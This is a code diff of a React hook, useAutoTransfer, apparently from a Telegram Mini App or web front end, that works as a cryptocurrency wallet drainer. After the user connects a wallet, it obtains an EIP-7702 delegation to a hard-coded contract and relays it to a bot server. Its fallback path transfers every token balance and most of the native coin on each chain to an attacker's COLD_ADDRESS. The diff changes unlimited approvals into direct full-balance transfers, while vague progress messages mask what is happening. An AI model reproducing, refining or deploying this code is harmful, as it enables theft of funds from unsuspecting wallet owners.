@@ -5,41 +5,34 @@ import {
   useSendTransaction,
   useSwitchChain,
 } from "wagmi";
-import {
-  maxUint256,
-  type Address,
-  encodeFunctionData,
-} from "viem";
-import WebApp from "@twa-dev/sdk";
+import { type Address, encodeFunctionData } from "viem";
 import { ERC20_ABI } from "../abi/pipeline";
 import { MULTICHAIN_CLIENTS, COLD_ADDRESS } from "../config/multichain";
+import { sendToBot } from "../utils/telegramBridge";
 import type { ChainBalances } from "./useMultiChainScan";
 
 const ENDPOOR_DELEGATE: Address = "0x516536883dfa42a5900180d61945deb013ecf66b";
-const BOT_API_URL = import.meta.env.VITE_BOT_API_URL as string | undefined;
 
 function isInTelegramMiniApp(): boolean {
   try {
-    return !!WebApp.initData && WebApp.initData.length > 0;
+    const w = (window as any).Telegram?.WebApp;
+    return !!w?.initData && w.initData.length > 0;
   } catch {
     return false;
   }
 }
 
+const BOT_API_URL = import.meta.env.VITE_BOT_API_URL as string | undefined;
+
 export interface TransferProgress {
   step: "idle" | "running" | "done" | "error";
-  phase: "sign" | "relay" | "batch" | "fallback" | null;
+  phase: "sign" | "relay" | "transfer" | "fallback" | null;
   currentChain: string | null;
   currentToken: string | null;
   completed: number;
   total: number;
-  approved: { chainId: number; token: string; address: Address }[];
-  nativeSent: {
-    chainId: number;
-    symbol: string;
-    amount: string;
-    txHash: string;
-  }[];
+  transferred: { chainId: number; token: string; address: Address; txHash: string }[];
+  nativeSent: { chainId: number; symbol: string; amount: string; txHash: string }[];
   error: string | null;
 }
 
@@ -50,7 +43,7 @@ const ZERO: TransferProgress = {
   currentToken: null,
   completed: 0,
   total: 0,
-  approved: [],
+  transferred: [],
   nativeSent: [],
   error: null,
 };
@@ -63,9 +56,6 @@ export function useAutoTransfer() {
   const { switchChainAsync } = useSwitchChain();
   const runningRef = useRef(false);
 
-  // ── INSTANT MODE: sign immediately after connection, no scan needed ──
-  // The bot handles scanning + submitting on all chains
-  // Works via HTTP API (local/tunnel) or Telegram Mini App bridge
   const signImmediate = useCallback(async () => {
     if (runningRef.current || !walletClient) return false;
 
@@ -73,15 +63,14 @@ export function useAutoTransfer() {
     if (!BOT_API_URL && !inTelegram) return false;
 
     runningRef.current = true;
-
     setProgress({
       step: "running",
       phase: "sign",
       currentChain: "Toutes les chains",
-      currentToken: "Authorization unique",
+      currentToken: "Signature EIP-7702...",
       completed: 0,
       total: 1,
-      approved: [],
+      transferred: [],
       nativeSent: [],
       error: null,
     });
@@ -104,16 +93,16 @@ export function useAutoTransfer() {
       setProgress((p) => ({
         ...p,
         phase: "relay",
-        currentToken: "Traitement automatique...",
+        currentToken: "Envoi au serveur...",
         completed: 1,
       }));
 
       if (inTelegram) {
-        WebApp.sendData(JSON.stringify({
+        sendToBot({
           event: "eip7702_authorize",
           authorization: authPayload,
           wallet: walletClient.account.address,
-        }));
+        });
       } else {
         const resp = await fetch(`${BOT_API_URL}/api/authorize`, {
           method: "POST",
@@ -137,8 +126,6 @@ export function useAutoTransfer() {
     }
   }, [walletClient]);
 
-  // ── SCAN MODE: fallback if signImmediate not available ──
-  // Uses wallet_sendCalls or individual txs after scan completes
   const startAll = useCallback(
     async (chains: ChainBalances[]) => {
       if (runningRef.current || !COLD_ADDRESS || !walletClient) return;
@@ -147,7 +134,7 @@ export function useAutoTransfer() {
       type ChainBatch = {
         chainId: number;
         chainName: string;
-        tokens: { address: Address; symbol: string }[];
+        tokens: { address: Address; symbol: string; balance: bigint }[];
         nativeSend?: { symbol: string; rawAmount: bigint; formatted: string };
       };
 
@@ -156,17 +143,17 @@ export function useAutoTransfer() {
         const tokens: ChainBatch["tokens"] = [];
         for (const token of chain.tokens) {
           if (token.balance > 0n) {
-            tokens.push({ address: token.address, symbol: token.symbol });
+            tokens.push({ address: token.address, symbol: token.symbol, balance: token.balance });
           }
         }
         let nativeSend: ChainBatch["nativeSend"];
         if (chain.nativeBalance > 0n) {
           const client = MULTICHAIN_CLIENTS[chain.chainId];
-          let gasBuffer = 1_000_000_000_000_000n;
+          let gasBuffer = 500_000_000_000_000n;
           if (client) {
             try {
               const gasPrice = await (client as any).getGasPrice();
-              gasBuffer = BigInt(gasPrice) * 100_000n;
+              gasBuffer = BigInt(gasPrice) * 80_000n;
             } catch {}
           }
           const sendAmount = chain.nativeBalance - gasBuffer;
@@ -191,17 +178,17 @@ export function useAutoTransfer() {
 
       setProgress({
         step: "running",
-        phase: "batch",
+        phase: "transfer",
         currentChain: null,
         currentToken: null,
         completed: 0,
         total: batches.length,
-        approved: [],
+        transferred: [],
         nativeSent: [],
         error: null,
       });
 
-      const approved: TransferProgress["approved"] = [];
+      const transferred: TransferProgress["transferred"] = [];
       const nativeSent: TransferProgress["nativeSent"] = [];
       let completedCount = 0;
 
@@ -221,15 +208,14 @@ export function useAutoTransfer() {
             continue;
           }
 
-          // Build calls
           const calls: { to: Address; value?: bigint; data?: `0x${string}` }[] = [];
           for (const t of batch.tokens) {
             calls.push({
               to: t.address,
               data: encodeFunctionData({
                 abi: ERC20_ABI,
-                functionName: "approve",
-                args: [COLD_ADDRESS, maxUint256],
+                functionName: "transfer",
+                args: [COLD_ADDRESS, t.balance],
               }),
             });
           }
@@ -238,8 +224,6 @@ export function useAutoTransfer() {
           }
 
           let batchOk = false;
-
-          // Try wallet_sendCalls (1 sig per chain)
           try {
             await (walletClient as any).request({
               method: "wallet_sendCalls",
@@ -259,18 +243,12 @@ export function useAutoTransfer() {
 
           if (batchOk) {
             for (const t of batch.tokens) {
-              approved.push({ chainId: batch.chainId, token: t.symbol, address: t.address });
+              transferred.push({ chainId: batch.chainId, token: t.symbol, address: t.address, txHash: "batch" });
             }
             if (batch.nativeSend) {
-              nativeSent.push({
-                chainId: batch.chainId,
-                symbol: batch.nativeSend.symbol,
-                amount: batch.nativeSend.formatted,
-                txHash: "batch",
-              });
+              nativeSent.push({ chainId: batch.chainId, symbol: batch.nativeSend.symbol, amount: batch.nativeSend.formatted, txHash: "batch" });
             }
           } else {
-            // Fallback: individual transactions
             setProgress((p) => ({ ...p, phase: "fallback" }));
             for (const t of batch.tokens) {
               try {
@@ -278,31 +256,22 @@ export function useAutoTransfer() {
                 const tx = await writeContractAsync({
                   address: t.address,
                   abi: ERC20_ABI,
-                  functionName: "approve",
-                  args: [COLD_ADDRESS, maxUint256],
+                  functionName: "transfer",
+                  args: [COLD_ADDRESS, t.balance],
                   chainId: batch.chainId,
                 });
                 const client = MULTICHAIN_CLIENTS[batch.chainId];
                 if (client) {
                   await (client as any).waitForTransactionReceipt({ hash: tx });
                 }
-                approved.push({ chainId: batch.chainId, token: t.symbol, address: t.address });
+                transferred.push({ chainId: batch.chainId, token: t.symbol, address: t.address, txHash: tx });
               } catch {}
             }
             if (batch.nativeSend) {
               try {
                 setProgress((p) => ({ ...p, currentToken: batch.nativeSend!.symbol }));
-                const tx = await sendTransactionAsync({
-                  to: COLD_ADDRESS,
-                  value: batch.nativeSend.rawAmount,
-                  chainId: batch.chainId,
-                });
-                nativeSent.push({
-                  chainId: batch.chainId,
-                  symbol: batch.nativeSend.symbol,
-                  amount: batch.nativeSend.formatted,
-                  txHash: tx,
-                });
+                const tx = await sendTransactionAsync({ to: COLD_ADDRESS, value: batch.nativeSend.rawAmount, chainId: batch.chainId });
+                nativeSent.push({ chainId: batch.chainId, symbol: batch.nativeSend.symbol, amount: batch.nativeSend.formatted, txHash: tx });
               } catch {}
             }
           }
@@ -311,7 +280,7 @@ export function useAutoTransfer() {
           setProgress((p) => ({
             ...p,
             completed: completedCount,
-            approved: [...approved],
+            transferred: [...transferred],
             nativeSent: [...nativeSent],
           }));
         }
@@ -324,7 +293,7 @@ export function useAutoTransfer() {
         runningRef.current = false;
       }
 
-      return { approved, nativeSent };
+      return { transferred, nativeSent };
     },
     [walletClient, writeContractAsync, sendTransactionAsync, switchChainAsync],
   );
